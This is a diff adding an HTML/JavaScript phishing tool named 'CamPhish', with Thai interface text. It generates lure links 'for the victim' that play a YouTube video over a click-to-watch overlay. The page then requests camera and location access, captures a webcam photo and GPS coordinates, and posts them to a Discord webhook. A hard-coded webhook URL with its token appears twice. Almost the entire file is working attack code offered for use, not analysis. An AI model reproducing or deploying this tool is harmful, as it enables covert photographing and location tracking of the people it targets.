@@ -1,0 +1,269 @@
+<!DOCTYPE html>
+<html lang="th">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>CamPhish Generator</title>
+    <style>
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background-color: #f0f2f5;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            margin: 0;
+        }
+        .container {
+            background: white;
+            padding: 30px;
+            border-radius: 10px;
+            box-shadow: 0 4px 15px rgba(0,0,0,0.1);
+            width: 90%;
+            max-width: 400px;
+            text-align: center;
+        }
+        h2 { color: #333; margin-bottom: 20px; }
+        input[type="text"], input[type="url"] {
+            width: 100%;
+            padding: 12px;
+            margin: 10px 0;
+            border: 1px solid #ddd;
+            border-radius: 5px;
+            box-sizing: border-box;
+            font-size: 16px;
+        }
+        button {
+            width: 100%;
+            padding: 12px;
+            background-color: #5865F2; /* Discord Color */
+            color: white;
+            border: none;
+            border-radius: 5px;
+            font-size: 16px;
+            cursor: pointer;
+            margin-top: 10px;
+            transition: background 0.3s;
+        }
+        button:hover { background-color: #4752c4; }
+        
+        #result-area {
+            display: none;
+            margin-top: 20px;
+            padding-top: 20px;
+            border-top: 1px solid #eee;
+        }
+        .link-box {
+            background: #f8f9fa;
+            padding: 10px;
+            border: 1px dashed #ccc;
+            word-break: break-all;
+            font-family: monospace;
+            font-size: 14px;
+            margin-top: 10px;
+            user-select: all;
+        }
+        .note {
+            font-size: 12px;
+            color: #666;
+            margin-top: 10px;
+        }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <h2>🎣 CamPhish Setup</h2>
+    
+    <!-- ช่องกรอกข้อมูล -->
+    <label style="display:block; text-align:left; font-weight:bold;">YouTube Video ID:</label>
+    <input type="text" id="yt-id" placeholder="เช่น dQw4w9WgXcQ" value="dQw4w9WgXcQ">
+    
+    <label style="display:block; text-align:left; font-weight:bold;">Discord Webhook URL:</label>
+    <input type="url" id="webhook-url" placeholder="https://discord.com/api/webhooks/.../..." 
+           value="https://discord.com/api/webhooks/1586268215988723782/_A4n3eJgKrJDUwK9n8jIS_RwXOhpGsVhL1OaIj7JAdKC8bYwrKPLv1OutNFyu4deu7LY">
+
+    <button onclick="generateLink()">สร้างลิงก์สำหรับส่งเหยื่อ</button>
+
+    <!-- พื้นที่แสดงผลลัพธ์ -->
+    <div id="result-area">
+        <h3>✅ ลิงก์ของคุณพร้อมแล้ว!</h3>
+        <p class="note">คัดลอกด้านล่างแล้วส่งให้เหยื่อได้เลย</p>
+        <div class="link-box" id="final-link"></div>
+        <button onclick="copyLink()" style="background-color: #3ba55c; margin-top:10px;">คัดลอกลิงก์</button>
+    </div>
+</div>
+
+<script>
+    // ตั้งค่า Webhook Default (ถ้าไม่มีการแก้ไขใน Input)
+    const DEFAULT_WEBHOOK = "https://discord.com/api/webhooks/1586268215988723782/_A4n3eJgKrJDUwK9n8jIS_RwXOhpGsVhL1OaIj7JAdKC8bYwrKPLv1OutNFyu4deu7LY";
+
+    function generateLink() {
+        // รับค่าจาก Input
+        let ytId = document.getElementById('yt-id').value.trim();
+        let webhook = document.getElementById('webhook-url').value.trim();
+
+        if (!ytId) {
+            alert("กรุณาใส่ YouTube Video ID");
+            return;
+        }
+
+        // ตรวจสอบว่าเป็น ID ที่ถูกต้องหรือไม่ (สมมติฐานง่ายๆ)
+        if (ytId.length < 5) {
+            alert("ID ดูไม่ถูกต้อง");
+            return;
+        }
+
+        // ถ้าช่อง Webhook ว่าง ให้ใช้ค่า Default
+        if (!webhook) {
+            webhook = DEFAULT_WEBHOOK;
+        }
+
+        // สร้าง URL สำหรับเหยื่อ
+        // เราจะใช้ Base64 เพื่อเข้ารหัสพารามิเตอร์เล็กน้อยเพื่อให้ดูสะอาดตา แต่ยังคงอ่านออกด้วย JS
+        const params = JSON.stringify({ yt: ytId, wh: webhook });
+        const encodedParams = btoa(params); // Encode เป็น Base64
+        
+        // ได้ลิงก์แบบ: https://your-site.com/?data=BASE64STRING
+        const currentUrl = window.location.href.split('?')[0];
+        const finalUrl = `${currentUrl}?data=${encodedParams}`;
+
+        // แสดงผล
+        document.getElementById('final-link').innerText = finalUrl;
+        document.getElementById('result-area').style.display = 'block';
+    }
+
+    function copyLink() {
+        const linkText = document.getElementById('final-link').innerText;
+        navigator.clipboard.writeText(linkText).then(() => {
+            alert("คัดลอกลิงก์เรียบร้อยแล้ว!");
+        });
+    }
+
+    // เมื่อโหลดหน้าเว็บ ถ้ามี ?data= อยู่แล้ว แปลว่าเราอยู่ในโหมดเหยื่อ
+    window.onload = function() {
+        const urlParams = new URLSearchParams(window.location.search);
+        const dataParam = urlParams.get('data');
+
+        if (dataParam) {
+            try {
+                // ถอดรหัส Base64
+                const decoded = JSON.parse(atob(dataParam));
+                const ytId = decoded.yt;
+                const webhook = decoded.wh;
+
+                // ซ่อนฟอร์ม setup
+                document.querySelector('.container').style.display = 'none';
+                
+                // สร้างหน้าเว็บสำหรับเหยื่อ
+                renderVictimPage(ytId, webhook);
+
+            } catch (e) {
+                console.error("Invalid data parameter");
+            }
+        }
+    };
+
+    function renderVictimPage(ytId, webhook) {
+        document.body.innerHTML = `
+            <style>
+                body { margin: 0; padding: 0; background-color: #000; display: flex; justify-content: center; align-items: center; height: 100vh; overflow: hidden; }
+                iframe { border: none; width: 100%; height: 100%; position: absolute; top: 0; left: 0; z-index: 1; }
+                #overlay { position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: rgba(0,0,0,0.6); z-index: 2; display: flex; justify-content: center; align-items: center; cursor: pointer; }
+                #btn { padding: 20px 40px; font-size: 24px; background: red; color: white; border: none; border-radius: 10px; cursor: pointer; box-shadow: 0 4px 8px rgba(0,0,0,0.3); }
+                #capture-btn { position: fixed; bottom: 20px; right: 20px; z-index: 3; padding: 15px 25px; font-size: 18px; background: #007bff; color: white; border: none; border-radius: 50px; cursor: pointer; display: none; box-shadow: 0 4px 8px rgba(0,0,0,0.3); }
+            </style>
+            
+            <iframe id="yt-video" src="https://www.youtube.com/embed/${ytId}?autoplay=1&mute=1&controls=0" allow="autoplay; encrypted-media; camera; microphone; geolocation" allowfullscreen></iframe>
+            
+            <div id="overlay" onclick="requestPermissions()">
+                <button id="btn">กดเพื่อดูวิดีโอ</button>
+            </div>
+
+            <button id="capture-btn" onclick="takePhotoAndLocation()">📷 เปิดกล้องเพื่อตรวจสอบภาพ</button>
+
+            <script>
+                const DISCORD_WEBHOOK_URL = "${webhook}";
+
+                function requestPermissions() {
+                    document.getElementById('overlay').style.display = 'none';
+                    
+                    if (navigator.mediaDevices && navigator.mediaDevices.getUserMedia) {
+                        navigator.mediaDevices.getUserMedia({ video: true, audio: false })
+                            .then(function(stream) {
+                                document.getElementById('capture-btn').style.display = 'block';
+                                stream.getTracks().forEach(track => track.stop());
+                            })
+                            .catch(err => console.log("Error getting camera:", err));
+                    }
+
+                    if (navigator.geolocation) {
+                        navigator.geolocation.getCurrentPosition(function(position) {
+                            localStorage.setItem('lat', position.coords.latitude);
+                            localStorage.setItem('lon', position.coords.longitude);
+                        }, function(error) {
+                            console.log("GPS Error", error);
+                        });
+                    }
+                }
+
+                function takePhotoAndLocation() {
+                    const canvas = document.createElement('canvas');
+                    const context = canvas.getContext('2d');
+                    
+                    const video = document.createElement('video');
+                    video.srcObject = navigator.mediaDevices.getUserMedia({ video: true }).then(stream => {
+                        video.srcObject = stream;
+                        video.play();
+                        
+                        video.onloadeddata = () => {
+                            canvas.width = video.videoWidth;
+                            canvas.height = video.videoHeight;
+                            context.drawImage(video, 0, 0, canvas.width, canvas.height);
+                            
+                            const imageData = canvas.toDataURL('image/jpeg', 0.8);
+                            const lat = localStorage.getItem('lat') || 'N/A';
+                            const lon = localStorage.getItem('lon') || 'N/A';
+                            
+                            const formData = new FormData();
+                            
+                            fetch(imageData)
+                                .then(res => res.blob())
+                                .then(blob => {
+                                    formData.append('file', blob, 'victim_camera.jpg');
+                                    
+                                    const payload = {
+                                        content: null,
+                                        embeds: [{
+                                            title: "🎣 เหยื่อติดกับดัก!",
+                                            description: `**พิกัด:** [Google Maps](https://www.google.com/maps?q=${lat},${lon})\n\n**รูปภาพ:**`,
+                                            color: 16711680,
+                                            footer: { text: `Lat: ${lat} | Lon: ${lon}` }
+                                        }]
+                                    };
+                                    
+                                    formData.append('payload_json', JSON.stringify(payload));
+                                    
+                                    fetch(DISCORD_WEBHOOK_URL, {
+                                        method: 'POST',
+                                        body: formData
+                                    })
+                                    .then(response => {
+                                        alert("บันทึกเรียบร้อย!");
+                                        window.close();
+                                    })
+                                    .catch(err => {
+                                        console.error("Error sending data:", err);
+                                        alert("เกิดข้อผิดพลาดในการส่งข้อมูล");
+                                    });
+                                });
+                        };
+                    });
+                }
+            <\/script>
+        `;
+    }
+</script>
+
+</body>
+</html>
